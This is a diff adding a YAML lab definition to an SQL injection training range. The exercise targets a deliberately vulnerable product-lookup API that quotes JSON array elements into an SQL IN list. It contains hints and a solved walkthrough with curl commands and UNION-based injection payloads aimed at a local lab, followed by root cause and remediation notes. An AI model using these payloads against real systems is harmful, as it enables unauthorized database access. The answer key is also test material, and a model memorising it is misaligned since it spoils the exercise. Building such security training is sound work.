@@ -1,0 +1,95 @@
+# REST-03 — SKU lookup with a JSON array
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: REST-03
+order: 26
+title: SKU lookup with a JSON array
+category: rest-api
+technique: union
+api: rest
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: The injection point is one element of a typed JSON array.
+scenario: >-
+  The apps' barcode scanner and wish-list sync look up many products at once: they POST a JSON body whose
+  <code>skus</code> member is an array of strings. The API checks the JSON shape carefully, then quotes each element
+  into an <code>IN (…)</code> list without escaping it.
+objective: >-
+  Make the SKU lookup return a row in which every column is NULL, which proves you control the query's result set.
+application:
+  feature: api.products.lookup
+  feature_name: Mobile API product lookup by SKU
+  route: POST /api/v2/products/lookup
+  parameter: skus (elements of a JSON array)
+  query_context: Each element quoted inside IN ('…', '…'); 4 columns
+  verbose_errors: false
+  entry_point: /api/v2/products/lookup
+completion:
+  validator: null_row
+  condition: The lookup returned a row in which every column is NULL.
+  evidence: The rows of the lookup query are checked for a row made only of NULLs.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- UNI-01 helps.
+learning_objectives:
+- Build valid JSON bodies of the type a schema asks for, and inject inside them.
+- Close both a string and a parenthesis before a UNION.
+accounts: []
+hints:
+- The OpenAPI document says <code>skus</code> is an array of strings. A plain string or a number is refused before any SQL runs.
+- Each element ends up as <code>'element'</code> inside <code>IN ( … )</code>. Close the quote and the bracket.
+- Find the number of columns with <code>ORDER BY n</code>, then UNION as many NULLs.
+solution:
+  walkthrough:
+  - text: >-
+      Launch the lab and copy the shop tab's <code>nexamart_session</code> cookie. Every request below sends it:
+      without it the API answers from the live store, not your lab.
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A normal lookup, then the same with a string instead of an array (422) and a stray quote inside the array (500):'
+    code: |-
+      curl -s -b "$C" -H 'Content-Type: application/json' -d '{"skus": ["AUD-10013", "AUD-10026"]}' "$SHOP/api/v2/products/lookup"
+      curl -s -b "$C" -H 'Content-Type: application/json' -d '{"skus": "AUD-10013"}' "$SHOP/api/v2/products/lookup"
+      curl -s -b "$C" -H 'Content-Type: application/json' -d '{"skus": ["AUD-10013'"'"'"]}' "$SHOP/api/v2/products/lookup"
+  - text: 'Put the payload in a file so the shell does not touch the quotes. Close the string and the bracket, then count columns (ORDER BY 5 fails, 4 works):'
+    code: |-
+      printf '%s' '{"skus": ["x'"'"') ORDER BY 4-- -"]}' > lookup.json
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @lookup.json "$SHOP/api/v2/products/lookup"
+  - text: 'Append a row of four NULLs:'
+    code: |-
+      printf '%s' '{"skus": ["x'"'"') UNION SELECT NULL,NULL,NULL,NULL-- -"]}' > lookup.json
+      curl -s -b "$C" -H 'Content-Type: application/json' --data-binary @lookup.json "$SHOP/api/v2/products/lookup"
+  - text: 'The answer contains <code>{"id": null, "name": null, "price": null, "sku": null}</code>. Solved.'
+source_to_sink:
+- 'Source: skus (elements of a JSON array) — sent to POST /api/v2/products/lookup.'
+- 'Feature: Mobile API product lookup by SKU.'
+- >-
+  While this lab runs in vulnerable mode the API dispatches to products_by_skus() in vulnerable/api_rest.py; otherwise
+  the parameterised products_by_skus() runs, with one placeholder per element.
+- >-
+  Sink: each element is concatenated into the SQL text (Each element quoted inside IN ('…', '…'); 4 columns) and
+  executed by Database.raw() on MySQL 8, as this lab's own least-privilege account.
+- 'Observed: The lookup returned a row in which every column is NULL.'
+root_cause: >-
+  The handler validates the JSON structure (an array of 1 to 50 strings) but then builds the IN list by wrapping
+  each string in quotes. Schema validation checks types, not content: a well-typed string can still carry SQL.
+remediation: >-
+  Generate one placeholder per element (<code>IN (%s, %s, …)</code>) and pass the elements as driver parameters, as
+  products_by_skus() in repositories/api.py does. Defence in depth: a least-privilege database account per
+  application, statement timeouts and generic error answers.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-03
+  vulnerable: nexamart.storefront.vulnerable.api_rest.products_by_skus
+  secure: nexamart.storefront.repositories.api.products_by_skus
+regression_test: tests/test_labs.py::x_rest03
